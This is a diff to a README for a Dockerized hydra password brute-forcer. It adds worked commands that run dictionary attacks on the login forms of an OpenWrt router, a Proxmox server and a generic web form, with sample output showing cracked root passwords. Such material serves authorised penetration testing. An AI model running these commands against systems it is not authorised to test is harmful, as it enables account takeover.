@@ -1,7 +1,7 @@
 hydra
 =====
 
-A very fast network logon cracker which support many different services.
+[hydra][1] is a very fast network logon cracker which support many different services.
 
 - [x] openssl
 - [x] idn
@@ -20,36 +20,47 @@ A very fast network logon cracker which support many different services.
 - [x] Android specialities
 - [x] secure compile option support in gcc
 
-## docker-compose.yml
-
-```yaml
-hydra:
-  image: vimagick/hydra
-  command: sleep infinity
-  volumes:
-    - ./data:/data
-  working_dir: /data
-  restart: unless-stopped
-```
-
 # up and running
 
 ```bash
 $ docker-compose up -d
+$ docker-compose ps
+$ cd data
 
-$ docker-compose exec hydra bash
+# Press Ctrl-C && pkill hydra to exit
+$ alias hydra='docker exec hydra-hydra-1 hydra'
 
->>> cat passwd.txt
-    123456
-    admin
-    ...
+# https://github.com/danielmiessler/SecLists
+>>> head passwords.lst
+123456
+admin
+secret
+123abc
+abc123
 
->>> hydra -l admin -P passwd.txt -o hacked.txt http://www.target.com/login.php
-    [DATA] max 1 task per 1 server, overall 64 tasks, 3 login try (l:1/p:1), ~0 tries per task
-    [DATA] attacking service http-get on port 2812
-    [2812][http-get] host: ss.easypi.info   login: admin   password: admin
+# Docs
+>>> hydra -U http-post-form
+
+# General
+>>> hydra -vVf -t 5 -l admin -P passwords.lst "http-post-form://127.0.0.1:1880/hackme:username=^USER^&password=^PASS^:F=不正确"
+
+# OpenWrt
+>>> hydra -vVf -t 1 -l root -P passwords.lst -o results.txt "http-post-form://192.168.1.1:80/cgi-bin/luci/:luci_username=^USER^&luci_password=^PASS^:F=Forbidden"
+    [80][http-post-form] host: 192.168.1.1   login: root   password: admin
     1 of 1 target successfully completed, 1 valid password found
 
->>> cat hacked.txt
-    [2812][http-get] host: ss.easypi.info   login: admin   password: admin
+# Proxmox
+>>> hydra -vVf -t 1 -l root -P passwords.lst -o results.txt "https-post-form://192.168.1.1:8006/api2/extjs/access/ticket:username=^USER^&password=^PASS^&realm=pam&new-format=1:F=failure"
+
+>>> cat results.txt
+    [80][http-post-form] host: 192.168.1.1   login: root   password: admin
+    [8006][http-post-form] host: 192.168.1.1   login: root   password: secret
 ```
+
+> [!Tip]
+> View more [examples][4]
+
+[1]: https://github.com/vanhauser-thc/thc-hydra
+[2]: https://github.com/vanhauser-thc/thc-hydra/blob/master/hydra-http-form.c
+[3]: https://www.kali.org/tools/hydra/
+[4]: https://github.com/Ilias1988/Hacking-Cheatsheets/blob/main/Hydra/README.md
